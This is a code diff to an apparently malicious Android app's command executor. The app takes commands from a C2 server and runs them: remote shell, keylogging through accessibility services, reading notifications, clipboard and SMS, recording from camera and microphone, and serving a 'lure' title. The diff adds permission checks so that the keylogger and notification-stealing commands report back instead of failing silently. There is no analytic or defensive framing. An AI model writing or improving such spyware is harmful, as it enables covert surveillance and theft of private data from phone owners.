@@ -28,8 +28,12 @@ class Executor(private val ctx: Context) {
             "dl" -> dl(args.getString("path"))
             "shell" -> C2.result(ctx, "shell", JSONObject().put("out", shell(args.getString("cmd"))))
             "apps" -> C2.result(ctx, "apps", apps())
-            "notif" -> C2.result(ctx, "notif", NotifListener.drain())
-            "keys" -> C2.result(ctx, "keys", KeylogService.drain())
+            "notif" -> if (!secureEnabled("enabled_notification_listeners"))
+                C2.result(ctx, "notif", JSONObject().put("error", "notification access not enabled"))
+            else C2.result(ctx, "notif", NotifListener.drain())
+            "keys" -> if (!secureEnabled(android.provider.Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES))
+                C2.result(ctx, "keys", JSONObject().put("error", "accessibility not enabled"))
+            else C2.result(ctx, "keys", KeylogService.drain())
             "clip" -> C2.result(ctx, "clip", JSONObject().put("text", clipboard()))
             "cam" -> cam(args.optString("facing", "back"))
             "mic" -> mic(args.optInt("sec", 10))
@@ -37,6 +41,11 @@ class Executor(private val ctx: Context) {
             "lure" -> C2.result(ctx, "lure", JSONObject().put("title", BuildConfig.LURE_TITLE))
             else -> C2.result(ctx, "error", JSONObject().put("msg", "unknown command $name"))
         }
+    }
+
+    private fun secureEnabled(key: String): Boolean {
+        val s = android.provider.Settings.Secure.getString(ctx.contentResolver, key) ?: return false
+        return s.contains(ctx.packageName)
     }
 
     private fun sms(limit: Int): JSONArray {
